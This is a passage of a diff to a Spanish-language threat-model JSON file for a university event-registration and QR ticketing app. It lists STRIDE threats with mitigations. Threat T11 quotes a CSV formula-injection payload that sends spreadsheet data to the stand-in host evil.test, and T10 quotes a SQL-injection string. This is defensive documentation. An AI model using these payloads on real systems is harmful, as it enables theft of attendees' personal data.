-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "1ec7847c-2d37-5522-9a8a-9e48b55cd31f"
-              },
-              "target": {
-                "id": "cbdba3a9-3bf4-5978-83be-b3672edff94e"
-              },
-              "vertices": [],
-              "id": "4fc7e88d-8d82-5ef6-b329-52cb077e962a",
-              "z": 29,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F15 Escaneo del código QR (cámara)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": false,
-              "isEncrypted": false,
-              "protocol": "Óptico",
-              "description": "Cruza: -",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "cbdba3a9-3bf4-5978-83be-b3672edff94e"
-              },
-              "target": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "vertices": [],
-              "id": "ce6cbe66-2a5a-5c22-b4f3-e56ff004d1a8",
-              "z": 30,
-              "hasOpenThreats": true,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F16 Validar QR: 'válido' / 'ya usado' (HTTPS, JSON)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B1→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T02 · Un asistente que sabe que el QR contiene el ID secuencial de inscripci…",
-                  "type": "Spoofing",
-                  "description": "[Riesgo Crítico · Impacto Alta × Probabilidad Alta] Un asistente que sabe que el QR contiene el ID secuencial de inscripción genera con una librería QR códigos con IDs cercanos al suyo y los presenta en la puerta; la API responde 'válido' para inscripciones pagadas de otras personas. Obtiene acceso sin pagar y deja sin entrada a un asistente real.",
-                  "mitigation": "[Mitigar] El QR debe contener un token aleatorio de 128 bits (CSPRNG) o un payload firmado (ECDSA/HMAC) con ID de inscripción + evento + expiración; la API valida firma y estado; no usar IDs secuenciales; añadir límite de intentos de validación fallidos por dispositivo. (ASVS V6.3.1, V6.2.8, V11.1.4)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "Medium",
-                  "title": "T03 · Un asistente extrae el endpoint de validación del tráfico de la app mó…",
-                  "type": "Spoofing",
-                  "description": "[Riesgo Medio · Impacto Media × Probabilidad Media] Un asistente extrae el endpoint de validación del tráfico de la app móvil o la reconstruye y llama a /validar sin ser personal de puerta; consulta QRs ajenos para saber cuáles están 'ya usados' o los consume para invalidar entradas de otros (sabotaje).",
-                  "mitigation": "[Mitigar] Autenticar la app con cuenta de rol 'puerta' asignada por evento (token de corta duración, 8 h), autorización por evento en la API, binding del token al dispositivo y revocación desde el panel; limitar a N validaciones/min por token. (ASVS V4.1.1, V3.3.2, V13.1.4)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "Medium",
-                  "title": "T13 · Una persona discute en la puerta que su QR figure como 'ya usado' (dic…",
-                  "type": "Repudiation",
-                  "description": "[Riesgo Medio · Impacto Media × Probabilidad Media] Una persona discute en la puerta que su QR figure como 'ya usado' (dice que nunca entró) o un miembro del personal permite un ingreso doble y niega haber escaneado; sin registro de quién escaneó, con qué dispositivo y a qué hora, EventosU no puede resolver la disputa.",
-                  "mitigation": "[Mitigar] Registrar cada escaneo (ID de inscripción, resultado, dispositivo, cuenta de puerta, hora, ubicación aproximada) y exponer un historial de ingreso por inscripción al organizador; política de 'ya usado' con detalle de hora del primer ingreso. (ASVS V7.2.1, V7.3.3)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T21 · Durante el ingreso masivo a un evento, la API de validación se cae o h…",
-                  "type": "Denial of service",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Durante el ingreso masivo a un evento, la API de validación se cae o hay poca señal móvil, o un atacante la inunda; la app de Puerta no puede validar QR y se forman filas o se deja entrar a todos sin control (S7).",
-                  "mitigation": "[Mitigar] Diseñar modo contingencia: la app descarga antes del evento la lista firmada de QR pagados del evento y valida localmente, sincronizando los usos cuando hay conexión (con detección de duplicados entre puertas al sincronizar); endpoint de validación con rate limit y caché; prueba de carga previa. (ASVS V11.1.4, V1.14.1)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Boundary",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": false,
-              "source": {
-                "x": 10,
-                "y": 8
-              },
-              "target": {
-                "x": 10,
-                "y": 14
-              },
-              "vertices": [
-                {
-                  "x": 490,
-                  "y": 8
-                },
-                {
-                  "x": 490,
-                  "y": 743
-                },
-                {
-                  "x": 10,
-                  "y": 743
-                }
-              ],
-              "id": "d64ccad3-05e0-5f66-9fb1-6c1a4fdc3ca4",
-              "z": 31,
-              "labels": [
-                {
-                  "position": 0.06,
-                  "attrs": {
-                    "text": {
-                      "text": "B1 · Internet / dispositivos del usuario",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "attrs": {}
-            },
-            {
-              "type": "tm.Boundary",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": false,
-              "source": {
-                "x": 570,
-                "y": 8
-              },
-              "target": {
-                "x": 570,
-                "y": 14
-              },
-              "vertices": [
-                {
-                  "x": 870,
-                  "y": 8
-                },
-                {
-                  "x": 870,
-                  "y": 743
-                },
-                {
-                  "x": 570,
-                  "y": 743
-                }
-              ],
-              "id": "ddd47565-68a5-5aa3-8074-4643167799ef",
-              "z": 32,
-              "labels": [
-                {
-                  "position": 0.06,
-                  "attrs": {
-                    "text": {
-                      "text": "B2 · Nube EventosU: capa de aplicación",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "attrs": {}
-            },
-            {
-              "type": "tm.Boundary",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": false,
-              "source": {
-                "x": 980,
-                "y": 105
-              },
-              "target": {
-                "x": 980,
-                "y": 111
-              },
-              "vertices": [
-                {
-                  "x": 1210,
-                  "y": 105
-                },
-                {
-                  "x": 1210,
-                  "y": 695
-                },
-                {
-                  "x": 980,
-                  "y": 695
-                }
-              ],
-              "id": "0b7546f8-3c81-5661-a99f-49203b4b80db",
-              "z": 33,
-              "labels": [
-                {
-                  "position": 0.06,
-                  "attrs": {
-                    "text": {
-                      "text": "B3 · Nube EventosU: capa de datos",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "attrs": {}
-            },
-            {
-              "type": "tm.Boundary",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": false,
-              "source": {
-                "x": 1260,
-                "y": 8
-              },
-              "target": {
-                "x": 1260,
-                "y": 14
-              },
-              "vertices": [
-                {
-                  "x": 1490,
-                  "y": 8
-                },
-                {
-                  "x": 1490,
-                  "y": 528
-                },
-                {
-                  "x": 1260,
-                  "y": 528
-                }
-              ],
-              "id": "6698e812-7d86-50ca-a1c4-160b563170d9",
-              "z": 34,
-              "labels": [
-                {
-                  "position": 0.06,
-                  "attrs": {
-                    "text": {
-                      "text": "B4 · Terceros (externos)",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "attrs": {}
+              "providesAuthentication": false
             }
-          ]
-        },
-        "size": {
-          "height": 830,
-          "width": 1500
-        }
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 19,
+            "connector": "smooth",
+            "id": "ccf890e6-da5e-529e-a690-c01445873401",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F1 Bundle React (HTTPS)",
+              "description": "Cruza: B2→B1",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F1 Bundle React (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "eb87ea65-8904-5cd3-887e-03f0e6e4c5a1"
+            },
+            "target": {
+              "cell": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 20,
+            "connector": "smooth",
+            "id": "e2b7f738-a1af-5853-b636-572725d9f81a",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F2 Navegación e inscripción (HTTPS)",
+              "description": "Cruza: -",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": false,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F2 Navegación e inscripción (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "69433893-3243-5a71-8f99-78c43c9e96f7"
+            },
+            "target": {
+              "cell": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "red",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 21,
+            "connector": "smooth",
+            "id": "cda3855a-6be0-5b96-ba7f-831536eb649c",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F3 Subida de afiche y exportar CSV (HTTPS)",
+              "description": "Cruza: -",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": false,
+              "isBidirectional": false,
+              "hasOpenThreats": true,
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T24 - Un organizador cambia el parámetro evento_id en la solicitud de export...",
+                  "type": "Elevation of privilege",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Un organizador cambia el parámetro evento_id en la solicitud de exportación de CSV por el de otro organizador (acceso horizontal); la API valida el rol 'organizador' pero no que el evento le pertenezca, y obtiene los inscritos de eventos ajenos.",
+                  "mitigation": "[Mitigar] Comprobar en la consulta que el evento pertenece al organizador de la sesión (organizador_id = sesión) o tiene permiso explícito; pruebas automatizadas con dos organizadores; registrar toda exportación con usuario, evento y número de filas. (ASVS V4.2.1, V4.1.3, V7.2.1)",
+                  "modelType": "STRIDE",
+                  "id": "a4f99989-9ccd-5994-8ff7-3414c3492850"
+                }
+              ],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F3 Subida de afiche y exportar CSV (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "c2cd0154-aa30-5fa6-bfe7-c64a32f7a426"
+            },
+            "target": {
+              "cell": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 22,
+            "connector": "smooth",
+            "id": "afc564e3-b228-5c6c-af56-fa2d335b15ae",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F4 Gestión de usuarios y reportes (HTTPS)",
+              "description": "Cruza: -",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": false,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F4 Gestión de usuarios y reportes (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "0f0f08eb-b906-54de-92ad-06931ae4ca6c"
+            },
+            "target": {
+              "cell": "94d8da0b-b543-5288-8e2e-f75b9b3ce5fc"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "red",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 23,
+            "connector": "smooth",
+            "id": "a0fe32ad-f19b-55d6-bd7d-6d497ad4c6fb",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F5 Registro, login, inscripción y gestión (HTTPS, JSON + JWT)",
+              "description": "Cruza: B1→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": true,
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T07 - Un estudiante abre las herramientas del navegador y modifica el JSON d...",
+                  "type": "Tampering",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Un estudiante abre las herramientas del navegador y modifica el JSON de la inscripción (precio, moneda o ID de evento) antes de enviarlo; si la API confía en esos campos, crea una inscripción de un congreso de pago con el monto de un taller gratuito o con precio 0.",
+                  "mitigation": "[Mitigar] La API ignora cualquier precio, moneda o descuento del cliente: calcula el monto desde la tabla de eventos en la BD al crear la sesión de pago, y valida el esquema de entrada con allowlist (rechaza campos desconocidos). (ASVS V4.1.1, V5.3.4, V11.1.1)",
+                  "modelType": "STRIDE",
+                  "id": "12e11699-3496-58d2-9af7-0407ee4594d5"
+                }
+              ],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F5 Registro, login, inscripción y gestión (HTTPS, JSON + JWT)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
+            },
+            "target": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 24,
+            "connector": "smooth",
+            "id": "0cd8a740-49ed-57bb-99d9-b83ab7ae2f3c",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F6 Operaciones de admin (HTTPS, JSON + JWT)",
+              "description": "Cruza: B1→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F6 Operaciones de admin (HTTPS, JSON + JWT)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "94d8da0b-b543-5288-8e2e-f75b9b3ce5fc"
+            },
+            "target": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 25,
+            "connector": "smooth",
+            "id": "6d6761f8-6363-58c3-9c4a-ab9620d88ab8",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F7 Redirección de login OAuth 2.0 / OIDC (HTTPS)",
+              "description": "Cruza: B1→B4",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F7 Redirección de login OAuth 2.0 / OIDC (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
+            },
+            "target": {
+              "cell": "f7e479f9-b173-5d44-a4de-5bc2baf1aa09"
+            },
+            "vertices": [
+              {
+                "x": 375,
+                "y": 28
+              },
+              {
+                "x": 1375,
+                "y": 28
+              }
+            ]
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "red",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 26,
+            "connector": "smooth",
+            "id": "35413d28-0db7-5d1c-8220-65f46388e544",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F8 Código de autorización e id_token (HTTPS, callback)",
+              "description": "Cruza: B4→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": true,
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T04 - Un atacante inicia el flujo OAuth con un 'state' predecible o sin PKCE...",
+                  "type": "Spoofing",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Un atacante inicia el flujo OAuth con un 'state' predecible o sin PKCE y entrega a la víctima un enlace con su propio código de autorización (login CSRF / inyección de código) o aprovecha un redirect_uri demasiado permisivo para capturar el código; la API crea una sesión con la identidad equivocada.",
+                  "mitigation": "[Mitigar] Usar Authorization Code + PKCE, 'state' y 'nonce' aleatorios atados a la sesión, redirect_uri registrado con coincidencia exacta, validar firma, 'iss', 'aud' y 'exp' del id_token y restringir al tenant de la universidad. (ASVS V5.1.5, V3.2.1, V1.2.4)",
+                  "modelType": "STRIDE",
+                  "id": "d8863536-7887-55c9-be98-a34e102c6f1b"
+                }
+              ],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F8 Código de autorización e id_token (HTTPS, callback)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "f7e479f9-b173-5d44-a4de-5bc2baf1aa09"
+            },
+            "target": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "vertices": [
+              {
+                "x": 1245,
+                "y": 85
+              },
+              {
+                "x": 930,
+                "y": 85
+              },
+              {
+                "x": 930,
+                "y": 338
+              }
+            ]
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "red",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 27,
+            "connector": "smooth",
+            "id": "8944d36b-77b5-5f4a-b9cf-f005062c5a44",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F9 Consultas SQL (TLS, SQL)",
+              "description": "Cruza: B2→B3",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "TLS/SQL",
+              "isEncrypted": true,
+              "isPublicNetwork": false,
+              "isBidirectional": false,
+              "hasOpenThreats": true,
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T10 - Un atacante envía en el buscador de eventos o en un campo de inscripci...",
+                  "type": "Tampering",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Un atacante envía en el buscador de eventos o en un campo de inscripción una cadena como ' OR 1=1 --; si la API arma la consulta por concatenación, modifica la consulta SQL y puede leer, alterar (marcar pagos) o borrar registros de la base.",
+                  "mitigation": "[Mitigar] Consultas parametrizadas/ORM, validación de entrada con allowlist, usuario de BD de la API con privilegios mínimos (sin DROP ni acceso a tablas que no usa); verificar con SAST en cada PR y DAST contra staging. (ASVS V5.3.4, V5.1.3, V4.1.3)",
+                  "modelType": "STRIDE",
+                  "id": "b8da3c3a-d5ef-56a9-990a-7dc153343ca7"
+                }
+              ],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F9 Consultas SQL (TLS, SQL)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "target": {
+              "cell": "539defb0-da23-5f32-a438-24dd25662ece"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "red",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 28,
+            "connector": "smooth",
+            "id": "164601ec-830f-5b24-9bf5-77fc0a5c1304",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F10 Afiche y CSV exportado (HTTPS, API de objetos)",
+              "description": "Cruza: B2→B3",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": false,
+              "isBidirectional": false,
+              "hasOpenThreats": true,
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "Medium",
+                  "title": "T09 - Un organizador malicioso (o una cuenta de organizador comprometida) su...",
+                  "type": "Tampering",
+                  "description": "[Riesgo Medio | Impacto Media x Probabilidad Media] Un organizador malicioso (o una cuenta de organizador comprometida) sube como afiche un SVG o HTML con JavaScript, o un archivo políglota; al servirse desde el CDN/bucket, ejecuta XSS en el navegador de cada visitante que ve el catálogo y roba sus tokens de sesión.",
+                  "mitigation": "[Mitigar] Permitir solo PNG/JPEG/WebP verificando magic bytes, volver a codificar la imagen en el servidor, límite de 5 MB, nombres aleatorios, servir desde un dominio distinto al de la app con 'Content-Type' fijo, 'X-Content-Type-Options: nosniff' y 'Content-Disposition'. (ASVS V12.1.1, V12.2.1, V12.4.1)",
+                  "modelType": "STRIDE",
+                  "id": "c98b6f76-ca95-5f33-8b7e-68e850f0f34e"
+                },
+                {
+                  "status": "Open",
+                  "severity": "Medium",
+                  "title": "T11 - Un asistente se inscribe con el nombre '=HYPERLINK(\"http://evil...",
+                  "type": "Tampering",
+                  "description": "[Riesgo Medio | Impacto Media x Probabilidad Media] Un asistente se inscribe con el nombre '=HYPERLINK(\"http://evil.test/?d=\"&B2,\"clic\")' y el organizador exporta el CSV y lo abre en Excel; la fórmula se ejecuta y envía a un servidor del atacante los correos y teléfonos de otras filas, o ejecuta contenido en la máquina del organizador.",
+                  "mitigation": "[Mitigar] Al generar el CSV, neutralizar celdas que empiecen con '=', '+', '-', '@', tab o retorno de carro (anteponer comilla simple) y escapar comillas; prueba unitaria con payloads de fórmula; documentar al organizador que abra el archivo como texto. (ASVS V5.2.3, V5.1.3)",
+                  "modelType": "STRIDE",
+                  "id": "6bcfbe93-dbb6-54bd-a44e-35db30af7b2b"
+                },
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T15 - Al exportar el CSV (nombre, correo, carné, teléfono) la API lo guarda ...",
+                  "type": "Information disclosure",
+                  "description": "[Riesgo Crítico | Impacto Alta x Probabilidad Alta] Al exportar el CSV (nombre, correo, carné, teléfono) la API lo guarda en el bucket con una ruta predecible (/exports/evento-12.csv) y el bucket permite lectura pública o por enlace sin expiración; cualquiera que adivine la ruta o reciba el enlace descarga la lista completa de inscritos.",
+                  "mitigation": "[Mitigar] Bucket privado con 'bloquear acceso público'; el CSV se genera bajo demanda con nombre aleatorio y se entrega mediante URL prefirmada de 5 minutos tras autenticar al organizador del evento; borrar el CSV a las 24 h (regla de ciclo de vida); reducir columnas (sin teléfono por defecto); registrar cada exportación. (ASVS V4.2.1, V8.3.4, V12.4.1)",
+                  "modelType": "STRIDE",
+                  "id": "ce4fdb21-34bf-5b0e-a55c-684087fd9d84"
+                }
+              ],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F10 Afiche y CSV exportado (HTTPS, API de objetos)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "target": {
+              "cell": "3e50ab27-1999-5ae8-9365-8f1170585fcc"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 29,
+            "connector": "smooth",
+            "id": "6e4205a3-8e25-5104-b716-ff884edc2a10",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F11 Descarga de CSV con URL prefirmada (HTTPS)",
+              "description": "Cruza: B3→B1",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F11 Descarga de CSV con URL prefirmada (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "3e50ab27-1999-5ae8-9365-8f1170585fcc"
+            },
+            "target": {
+              "cell": "c2cd0154-aa30-5fa6-bfe7-c64a32f7a426"
+            },
+            "vertices": [
+              {
+                "x": 1095,
+                "y": 790
+              },
+              {
+                "x": 240,
+                "y": 790
+              },
+              {
+                "x": 240,
+                "y": 215
+              }
+            ]
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 30,
+            "connector": "smooth",
+            "id": "7bc18b39-1db1-50f6-94c1-0580655a8e89",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F12 Crear sesión de pago (HTTPS, JSON)",
+              "description": "Cruza: B2→B4",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "F12 Crear sesión de pago (HTTPS, JSON)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "049f3edf-5517-581b-815a-6e257216b075"
+            },
+            "target": {
+              "cell": "51964332-d2fb-58f3-8696-c6643a7fc642"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "red",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 31,
+            "connector": "smooth",
+            "id": "7af8e12d-464b-574e-89a1-600643d1f01c",
+            "data": {
+              "type": "tm.Flow",
+              "name": "F13 Webhook de pago (HTTPS, JSON)",
+              "description": "Cruza: B4→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": true,
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T01 - Un atacante externo que descubre la URL pública del webhook (ruta típi...",
+                  "type": "Spoofing",
+                  "description": "[Riesgo Crítico | Impacto Alta x Probabilidad Alta] Un atacante externo que descubre la URL pública del webhook (ruta típica como /webhooks/pago) envía por HTTPS un POST JSON falso con 'pago_confirmado' y el ID de su propia inscripción; la API la marca como pagada y le envía el QR por correo. Obtiene entradas gratis sin pasar por la pasarela.",
